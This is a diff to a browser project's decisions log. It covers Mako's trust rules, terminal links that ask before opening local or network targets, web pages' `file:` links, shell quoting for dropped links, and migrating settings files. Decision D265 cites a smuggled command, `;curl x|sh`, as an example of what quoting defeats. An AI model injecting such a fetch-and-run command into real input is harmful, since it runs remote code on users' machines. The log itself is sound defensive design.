@@ -18,7 +18,7 @@ Security can't be judged until what's trusted is stated. For this project:
 - **Trusted:**
   - our own code (Rust, D2);
   - the engine the operating system supplies (D1, D49);
-  - the packages on the trusted list: the dependencies in `Cargo.toml` (the latest added by D225: `comrak`, the Markdown parser, and `math-core`, its maths), and xterm.js in `assets/terminal/vendor`. A package is trusted for its stable features; its experimental and deprecated features count as untrusted (D9, D20, D68). A deprecated item a dependency uses inside its own code doesn't count against it (D191);
+  - the packages on the trusted list: the dependencies in `Cargo.toml` (the latest added by D225: `comrak`, the Markdown parser, and `math-core`, its maths), and xterm.js and its add-ons in `assets/terminal/vendor`. A package is trusted for its stable features; its experimental and deprecated features count as untrusted (D9, D20, D68). A deprecated item a dependency uses inside its own code doesn't count against it (D191);
   - the tools the tests run outside `Cargo.toml` (cargo-mutants, Xvfb, xdotool, tesseract, xclip and the like), as part of the user's own machine. [Human to rule: trust test tools this way, or record each as a decision like a package.]
   - the user, and their own machine, including the shell in the terminal.
 - **Untrusted:** outside data, wherever it travels: web pages and what they carry, the contents of files, and program output.
@@ -87,7 +87,7 @@ Where the platforms differ, a question can get a different answer on each platfo
 
 **A debug build may add logging, never behaviour** (the Human, 2026-11-28 09:00–09:07): a debug or test build differs from the release build only in what it records. It opens no port, takes no extra command, and loosens no check. Tests drive the app from outside, as a person would. It applies to both tracks, this repository and `mako-browser`. Evidence: the removal of the Chromium track's test-only remote debugging port (2026-11-28). **Scope** (the Human, 2026-11-28 09:15): it governs every build a person runs, debug or release. The `test-hooks` build (WHAT, "Test hooks") is outside it: it is never shipped or handed to anyone and exists only for the automated suite, which drives it with stand-in servers, exit timers and the pane's drag driver. Rejected: rewriting the suite to drive only from outside (weeks of work for no user-facing gain).
 
-**Take the safer path, and say so once** (the Human, 2026-12-01; worded 2026-12-04): when Mako can't honour a saved choice, or changes one on its own, it takes the safer path, says so once in the right pane's Notices tab, and offers one click to what you chose. Never a dialog. Not at quit, where you are present and asked directly (D226). Evidence: D227 (trust at launch); D31 (a damaged lanes file set aside and said once); D230; the deferred Appearance notice. Reopen trigger: notices pile up at launch often enough to be noise.
+**Solve loudly** (the Human, 2026-12-09 07:52; merged at 21:19 with "Take the safer path, and say so once", 2026-12-01, worded 2026-12-04): when Mako must choose between refusing and guessing, it does neither silently. It says what doesn't fit and offers a one-click fix, or applies a safe fix and says so, with undo. Where it can't honour a saved choice, or changes one on its own, the safe fix is the safer path: it takes it, says so once in the right pane's Notices tab, and offers one click to what you chose. One notice per kind or per column, not per row; an answer applies to the whole column and is remembered. Never a dialog; not at quit, where you are present and asked directly (D226). **Scope:** user input and recoverable problems. Safety refusals stay: a boundary may ask instead of refusing (D260, D262), and is never loosened to avoid a word. Evidence: D227 (trust at launch); D31 (a damaged lanes file set aside and said once); D230; D267 (an older settings file's question); D260 and D262 (links that ask instead of being refused); D266 (a drop the shell can't be given is refused, and the terminal says why); the deferred Appearance notice. The survey of where Mako refuses or guesses today is kept in the Project's research notes (`solve-loudly-survey.md`); its fixes are open work (`HOW.md`). Reopen trigger: notices pile up often enough to be noise.
 
 **A lean core: heavy capabilities are optional parts, fetched the first time you use them** (the Human, 2026-12-01). No optional part is built yet. Evidence: D225 (full Pandoc, and drawing Mermaid diagrams, as optional parts later). Reopen trigger: an optional part is needed by most users.
 
@@ -308,7 +308,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 - **Known risk:** In full screen a page can draw a fake address bar (B20, D66).
 - **Known risk:** A public frame inside a local app is judged as that app, so it can reach the local network (B1, G17; accepted for now by the Human, 2026-11-10).
 - **Reopen trigger:** WebKit marks its local-network setting stable (then Let it do its job).
-- **Changed by:** D215 (a password typed before a host is a member of the trust switch: refused at its safer form, opened as a sign-in at its looser one).
+- **Changed by:** D215 (a password typed before a host is a member of the trust switch: refused at its safer form, opened as a sign-in at its looser one); D262 (a web page's `file:` link is still refused by WebKit, but the user's own click on one asks, and Open opens it).
 
 ### D21. Page clipboard reads
 - **Question:** May a page read the clipboard without the user pasting?
@@ -555,7 +555,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 - **Principles:** Trust, Familiarity.
 - **Changes:** D7, narrowed.
 - **Reopen trigger:** Planning M7: drops onto the terminal, checked like pastes.
-- **Changed by:** D185. The pane's drags are its own pointer events, not the system's drag and drop, so the pane takes no drop of any kind. The rule "drops from outside are ignored" holds without a check.
+- **Changed by:** D185. The pane's drags are its own pointer events, not the system's drag and drop, so the pane takes no drop of any kind. The rule "drops from outside are ignored" holds without a check. D221 (its reopen trigger: a terminal takes drops from outside, checked like pastes).
 
 ### D46. A site-data store per page, in memory
 - **Question:** Where do pages keep cookies and site data?
@@ -1008,6 +1008,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 - **Principles:** Familiarity, Trust.
 - **Changes:** D147 (a link opened behind is no longer one of its refusals).
 - **Reopen trigger:** The Linux check (W3) shows WebKitGTK allows more or less; the Linux bug (B101) is closed; or HTML files get Chrome's model.
+- **Changed by:** D262 ("a web page's links never open a local file" no longer holds: the user's own click on a web page's `file:` link asks, and Open opens it).
 
 ### D89. M10 is not part of v1
 - **Question:** Is M10 (what the window research doesn't fold into M4, and Windows) part of v1?
@@ -1487,6 +1488,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 ### D147. A page can't hand the launcher a local file
 - **Decision** (the Human, 2026-11-15): a link dragged from a web page onto the launcher (or the bar, D194) may not be a `file:`, `data:` or `blob:` address; it is refused (`blob:` added by the Human the same day). Drops from outside the browser (a file manager) and typed addresses are unaffected.
 - **Scope: drags only** (the Human, 2026-12-05 06:47). A link the user opens behind (D126, D166) is the user's own act, not the page handing a file: it opens behind what a click would open in place, under D88's rule for links. Until then a local page's `file:` link opened behind was refused as one of these. A `data:`, `blob:` or `javascript:` link opened behind is still refused.
+- **Scope: the launcher and the bar** (the Human, 2026-12-11 21:01). A `file:` link dragged onto a terminal becomes its quoted path at the prompt (D221, D265): typed, never opened or run until the user presses Return.
 - **Why:** A page mustn't steer the user into opening their own files, or content it made, with a typed address's standing. Browsers strip `file:` links from a page's drags for the same reason.
 - **Principles:** Security, Familiarity.
 - **Changes:** D143. **Changed by:** D88 (its scope, 2026-12-05).
@@ -1851,6 +1853,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 - **Principles:** Security (the guard); made against Trust's Keep it apart (D7), as a narrow, tested exception.
 - **Changes:** D7, D127.
 - **Reopen trigger:** After its test (the Human's words): the review of the probe that a pop-up's messages don't reach its opener's guard (HOW), and the widget guard on macOS.
+- **Changed by:** D262 (`makoGuard` carries one more message, on both systems: the user's click on a web page's `file:` link, `W` and its fields, which Rust takes only from a view showing an `http:` or `https:` page, against the page the browser has committed; on Linux, where the message doesn't name its frame, only if it names the page the view shows).
 
 ### D185. The pane's drag is the pointer's own (supersedes the HTML-drag designs)
 - **Question:** The Sidebar's drag was built on HTML drag and drop, first with an insertion marker, then with a live preview, then rebuilt so that nothing moves up or down and the release does what's shown. On the Mac it proved fragile: a hidden 200×200 view at the window's corner took drags, and macOS draws its own drag image. Rebuilt, where in a lane does a page land, and how is its copy drawn?
@@ -2198,6 +2201,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 - **Why:** Every terminal accepts drops, and the paste check already guards what text may reach the shell.
 - **Principles:** Familiarity; Security (the paste check). **Changes:** D45. **Closes:** G20.
 - **Reopen trigger:** A drop finds a way past the paste check.
+- **Changed by:** D265 (a dropped link is typed as one quoted word); D266 (a file or a link dropped on a shell Mako doesn't quote for is refused). As built (W1): a drop of only white space types nothing, and a name the shell can't be given exactly is refused, with the terminal's notice.
 
 ### D222. Middle-click into the terminal (G22)
 - **Question:** On Linux, middle-click pastes the primary selection, which a page's script can fill without a click. What does a terminal do with it?
@@ -2263,7 +2267,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
   - If the setting can't be read (a bad value, an unreadable file, or a missing line in a current-version file, D230), Mako launches **untrusted** and posts a notice with **Trust now** and **Settings** (D229).
 - **Why:** Since D201 a launch loads nothing until the user chooses, so starting trusted no longer signs a page in on its own: the switch is just already on when the user chooses. The setting keeps "always untrusted" for someone who shares a computer, under the master-switch principle. A failure to read the choice lands on the safer side, under the principle that Mako takes the safer path when it can't honour a saved choice.
 - **Rejected:** for a setting that can't be read, falling back to "as it was at quit", which fails open.
-- **Principles:** Trust is a customizable master switch; take the safer path, and say so once; Familiarity (browsers keep their state). **Changes:** D154 ("the switch is never stored").
+- **Principles:** Trust is a customizable master switch; Solve loudly (then "take the safer path, and say so once"); Familiarity (browsers keep their state). **Changes:** D154 ("the switch is never stored").
 - **Reopen trigger:** A shared-computer user is surprised by a trusted launch.
 
 ### D228. The table viewer: files only, read with Apache Arrow (G37)
@@ -2321,8 +2325,9 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
   - Saves write a temporary file and rename it, so a failed save never loses the file.
 - **Why:** A file that predates a setting is a cause to fix once (migration), not a case for every launch to guess at.
 - **Rejected:** treating a missing line as unset for ever.
-- **Principles:** Take the safer path, and say so once.
+- **Principles:** Solve loudly (then "take the safer path, and say so once").
 - **Reopen trigger:** None.
+- **Changed by:** D252 (version 4); D267 (an older file's missing key is read by what its own version required, so filling is no longer always silent, and a file that asks is left as it is until a save).
 
 ### D231. The Markdown viewer's reach and its reader
 - **Question:** What may a Markdown page load and open, from where may one be opened, and how are its files read without a stalled disk holding the browser?
@@ -2431,6 +2436,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 - **Principles:** Familiarity.
 - **Changes:** D206 (groups in one window become tabs); M6's T35, the Settings window's sections (its layout).
 - **Reopen trigger:** a tab's panel needs to scroll at the window's size.
+- **Changed by:** D250, D251 (General's Terminal group is on both systems: Shell, Font and Font size; Option as Meta stays the Mac's).
 
 ### D243. Linux's ☰ menu: a short top level of submenus (W5 amendment; reverses D188's "sections, not submenus")
 - **Question:** With every command in it, Linux's ☰ menu of sections was taller than an 800 px window, so it scrolled under the bar, and it grew with every command. How should it be arranged?
@@ -2492,6 +2498,7 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 - **Why:** As Terminal.app, iTerm2 and GNOME Terminal do; a plain click still selects text. The link takes the path every typed address takes, so the trust switch, the local-file rules (D88) and every refusal apply unchanged. Over (a): most tools print plain URLs. Over (c): surprising, and a lane may already hold two pages.
 - **Principles:** Familiarity; Security.
 - **Reopen trigger:** a link opened this way reaches something a typed address can't.
+- **Changed by:** D260 (a link that reaches what a page's link may not, a `file:` address or this machine or the local network, asks before it opens, so the typed rules no longer apply unchanged: they apply after the answer); D261 (hovering shows the link's real target).
 
 ### D250. The terminal's shell (W1)
 - **Question:** Can the user choose the shell a terminal runs?
@@ -2510,11 +2517,12 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 - **Reopen trigger:** None.
 
 ### D252. `settings.toml` version 4 (W1)
-- **Decision** (W1, 2026-12-07, following D230): version 4 adds the terminal's shell, font family and font size. Versions 1–3 are read, and the file is written again at once as version 4. An older file that is complete is moved on silently. An older file missing a key its own version was required to hold launches the safe way, as damage does (D230), and the right pane's notice says what was missing and offers the setting's choices; the answer is saved and the notice doesn't return (the Human, 2026-12-07 23:41).
-- **Why:** The user, not a silent default, decides what a damaged file meant, and until then the browser takes the safer path.
-- **Principles:** Take the safer path; Familiarity.
-- **Changes:** D230 (older versions keep their required keys).
+- **Decision** (W1, 2026-12-07, following D230): version 4 adds the terminal's shell (`shell`), font family (`terminal-font`) and font size (`terminal-font-size`), and while a question is open, the settings still to ask about (`ask`, D267). Versions 1–3 are read as D267 says.
+- **Why:** D230's rule: a new setting comes with a new version, so a file's version says which keys it must hold.
+- **Principles:** Solve loudly (then "take the safer path"); Familiarity.
+- **Changes:** D230.
 - **Reopen trigger:** None.
+- **Changed by:** D267 (what an older file's missing key means, which this entry first held).
 
 ### D253. The table viewer's query engine: a SQL subset of our own (W7; reopens D228)
 - **Question:** What runs the table viewer's queries?
@@ -2559,3 +2567,76 @@ Milestones are cited by the numbers HOW gives them since 2026-11-10 (HOW's "Earl
 ### D259. Saved queries (W7)
 - **Decision** (the Human, 2026-12-07 21:23): a query in the bar can be saved under a name, suggested under the bar as one types, and run when chosen; saved queries are kept in `queries.toml`, read and saved as `favorites.toml` is. Their design (one list for every table or one per file; how they are named, chosen and removed) comes to the Human before they are built (W7 task 6).
 - **Reopen trigger:** None.
+
+### D260. A terminal's link that reaches past a page asks first (W1)
+- **Question:** A terminal's link takes a typed address's standing (D249), so a link a program prints, its target hidden behind OSC 8 text, can reach what a page's link may not: a `file:` page, or a request to this machine or the local network. Should such a link open, be refused, or ask?
+- **Options:** (a) open it, as D249 has it; (b) give output links a page link's rules, refusing those; (c) ask before opening one, naming where it leads.
+- **Decision** (the Human, 2026-12-08 20:12–20:20): (c). A link to a `file:` address, or to this machine or the local network, asks in the terminal, with Open and Dismiss, naming the address as it would open; Open opens it as D249 says. One question per terminal; nothing is remembered, so the next click asks again. Any other link opens at once.
+- **Why:** The user decides, told where the link really leads. Over (a): an output line could open a local page with a typed address's standing, unseen. Over (b): it refuses links people use, such as `ls --hyperlink`'s and a local server's address.
+- **Principles:** Solve loudly (asking instead of refusing, which the Human ruled it covers); Security.
+- **Changes:** D249.
+- **Reopen trigger:** None recorded.
+
+### D261. A terminal link's hover shows its real target (W1)
+- **Question:** An OSC 8 link's text and its target can differ. How does the user see where it leads before a click?
+- **Options:** (A) hovering shows the target; (B) output links get a page link's rules; (C) accept it as it is.
+- **Decision** (the Human, 2026-12-08 20:12–20:20): (A); (B)'s job went to D260's question. The hover shows the address that would open: the whole host however long, a password masked, hidden and bidi characters as their codes, the rest cut in the middle past 200 characters. A link that won't open shows "Won't open:" and why. The hover and the opening read one decision, so they can't disagree.
+- **Why:** A link's text is the program's; its target is what opens. Browsers show the target on hover too.
+- **Principles:** Familiarity; Security.
+- **Reopen trigger:** None.
+
+### D262. A web page's `file:` links ask (W1 amendment)
+- **Question:** WebKit refuses a web page's link to a `file:` address with no word (D20). Should the user's click on one ask instead, and should other local navigations?
+- **Options:** (a) only `file:` links the user clicks ask; (b) those and clicked links to this machine or the local network; (c) every local navigation a page makes (links, redirects, forms).
+- **Decision** (the Human, 2026-12-08 20:38: before the demo; 20:51: (a)). The anchoring script reports the user's own click on a `file:` link in the top-level page through `makoGuard`, on both systems (D184 as changed); the browser asks in the right pane, naming the page's site and the file, with Open and Dismiss, and Open opens the address as typed. A page's links, redirects and forms to the local network open as before (D20). As built: a report is taken only against the page the browser has committed, and the question lasts while that page is shown; a link the typed checks refuse is refused with its notice and never asked about.
+- **Why:** A refusal with no word left the user stuck; the question says where the link leads and lets them choose. Over (b) and (c): local-network navigations open today, so asking would add questions where there were none, and more to build before the demo.
+- **Rejected for now:** (b) and (c).
+- **Principles:** Solve loudly; Security (the click is the user's, judged in Rust; nothing opens without Open or a remembered answer, D263).
+- **Changes:** D20 (a `file:` link left to WebKit); D88 ("a web page's links never open a local file"); D184 (`makoGuard`'s messages).
+- **Reopen trigger:** After the demo: which local navigations ask, (b) or (c), reconsidered alongside the Chromium track's asking (the Human, 2026-12-08 20:51).
+
+### D263. What an Open on a web page's `file:` link is remembered for (W1 amendment)
+- **Question:** Is the answer to a page's `file:` link question remembered, and for what?
+- **Options:** (a) nothing: every click asks; (b) remembered only while the switch is trusted, a flip to untrusted forgetting it. Within (b): (1a) per site, for any `file:` link from it; (1b) per site and exact file.
+- **Decision** (the Human, 2026-12-08 20:25: (b); 2026-12-09 08:13: (1b)). While trusted, Open keeps the pair of the asking page's origin and the file's address, as the typed checks normalised it, in memory only. A click on that file from that site opens with no question, where the click would open it. Another file, or the same file from another site, asks. A flip to untrusted forgets every pair; untrusted, nothing is kept; a relaunch starts with none. A sandboxed page (origin `null`) is never remembered, and a click made by a key always asks.
+- **Why:** Remembering is a looser form, so it follows the switch, and untrusted keeps nothing, as the shield's one rule says. Over (1a): one Open would let the site open any file it names (the design note from W1's review, 2026-12-08); per file, an answer vouches for that file alone.
+- **Rejected:** (a), a question again for a file already allowed; (1a).
+- **Principles:** Trust is a customizable master switch; the shield's one rule; Solve loudly (an answer is remembered).
+- **Reopen trigger:** None recorded.
+
+### D264. Modified clicks on a web page's `file:` link ask, and open behind (W1 amendment)
+- **Question:** A plain click on a page's `file:` link asks (D262). What do a middle click, a ⌘- or Ctrl-click and ⌘- or Ctrl-Return do?
+- **Options:** (a) ask too, and Open opens behind, as those clicks open any link (D166); (b) refuse them, as a page's `file:` link opened behind was.
+- **Decision** (the Human, 2026-12-09 21:19, 1a): (a). Open makes a lane that waits behind the page's, named by the link's text (D218), and loads the address as typed when selected; a remembered file (D263) opens behind with no question. A click with another modifier (Shift, Alt; ⌘ on Linux; Ctrl+⌘ on the Mac) is not asked about, and WebKit refuses it.
+- **Why:** A link opened behind opens what a click would (D166, D88 as changed). Refusing only the modified clicks while the plain one asked was inconsistent (W1's milestone code review).
+- **Principles:** Familiarity; Solve loudly.
+- **Reopen trigger:** None.
+
+### D265. A link dropped on a terminal is typed as one quoted word (W1)
+- **Question:** D221 makes a dropped file its quoted path, and dropped text goes through the paste check. What does a dropped link become?
+- **Options:** (a) typed bare, as text, through the paste check; (b) quoted for the shell as one word, as a file's path is.
+- **Decision** (the Human, 2026-12-08 19:20): (b). A link holding `;curl x|sh` or `$(…)` is one argument and runs nothing, even after Return. A local `file:` URL (no host, or `localhost`) is still its path.
+- **Why:** Bare, the shell reads a link's `;`, `|` and `$(`, so a crafted link could run a command at Return; quoted, it is an argument.
+- **Principles:** Security (Harden it); Familiarity.
+- **Changes:** D221.
+- **Reopen trigger:** None.
+
+### D266. Drops refused for a shell Mako can't quote for (W1)
+- **Question:** A dropped file or link is quoted for the terminal's shell (D221, D265). What of a shell whose quoting Mako doesn't know, such as tcsh and csh, which expand `!` even inside single quotes?
+- **Options:** (a) refuse a file or a link dropped on it, saying why in the terminal, while text still goes through the paste check; (b) quote as for POSIX `sh`; (c) type it bare.
+- **Decision** (2026-12-08, settled by the principle then named "Take the safer path, and say so once", now Solve loudly — no separate ruling needed; the Human, 2026-12-11 21:01: the rule covers it): (a). The shells Mako quotes for are known by the program's name: bash, zsh, ksh, ksh93 and mksh; fish; and sh, dash, ash, BusyBox, yash and posh, for which a name needing an escape is refused too. The shell judged is the one the terminal started, not one run inside it.
+- **Why:** A wrong quoting could run part of a name; the review found tcsh unsafe under (b). Refusing with a reason is safe and says so; text needs no quoting.
+- **Rejected:** (b), tcsh's `!`; (c), a name could run.
+- **Principles:** Solve loudly (refuse rather than guess, and say why); Security.
+- **Changes:** D221.
+- **Reopen trigger:** a shell people use is refused often enough to be worth quoting for.
+
+### D267. What an older settings file's missing key means (W1)
+- **Question:** D230 fills every key an older `settings.toml` lacks with its default, silently. A key the older version itself required, missing, is damage, not age; filled silently, a damaged At launch would launch as it was at quit. What does a missing key mean in an older file?
+- **Options:** (a) as D230: every key an older file lacks is its default, silently; (b) by the file's version: a key the version came before is its default, silently, and a key the version required is damage.
+- **Decision** (the Human, 2026-12-07 23:41–23:44, and on W1's review, 2026-12-08): (b). What each version required is what Mako wrote in it: version 1 nothing; version 2 its seven keys and the members blocking, site data and history; version 3 those and passwords in addresses. At launch or a trust member so missing is a question: the setting holds its safe value (Always untrusted; the member's safer form), the right pane asks with the setting's two choices, and only an answer settles it, there or in Settings. Any other required key so missing is damage at its default, as in a current file. As built: a file that asks is left as it is, so the next launch asks again; once another change is saved, version 4 keeps the open questions in `ask`, so a save can't settle them silently; an `ask` that can't say which are open asks every trust setting.
+- **Why:** The user, not a silent default, decides what a damaged file meant, and until then Mako takes the safer path. Over (a): a damaged older file could launch trusted with no word.
+- **Rejected:** (a).
+- **Principles:** Solve loudly (the safer path, said once, with the choice).
+- **Changes:** D230, D252.
+- **Reopen trigger:** None. Open beside it: a newer file read by an older Mako (`HOW.md`, G43).
